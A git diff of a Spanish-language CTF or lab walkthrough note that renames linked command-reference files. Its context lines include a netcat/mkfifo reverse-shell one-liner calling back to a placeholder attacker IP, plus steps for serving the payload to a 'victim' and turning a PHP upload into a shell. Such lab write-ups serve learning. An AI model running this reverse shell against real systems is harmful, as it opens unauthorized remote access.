@@ -149,7 +149,7 @@ rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc IP_LOCAL 4444 >/tmp/f
 
 ![[Pasted image 20261118023407.png]]
 
-**2 · Servirlo** con un `http.server` para que la víctima lo baje (y con **Penelope** escuchando en el 4444, ver `Comando Rapido/Penelope — reverse shell.md`):
+**2 · Servirlo** con un `http.server` para que la víctima lo baje (y con **Penelope** escuchando en el 4444, ver `Comando Rapido/Penelope.md`):
 
 ```bash
 python3 -m http.server 8080
@@ -201,4 +201,4 @@ cd /var/www && cat user.txt
 4. **`/uploads` + PHP = combinación clásica** para pasar de panel a shell.
 5. El `nmap` mostró el `httponly` ausente en `PHPSESSID` — pista de que las cookies aquí eran *in-game* manipulables.
 
-> Comandos relacionados: `Comando Rapido/Enumeracion web.md`, `Comando Rapido/Shells y transferencia.md`, `Comando Rapido/Fuerza bruta y crackeo.md`.
+> Comandos relacionados: `Comando Rapido/Gobuster.md`, `Comando Rapido/Reverse shells.md`, `Comando Rapido/Hydra.md`.
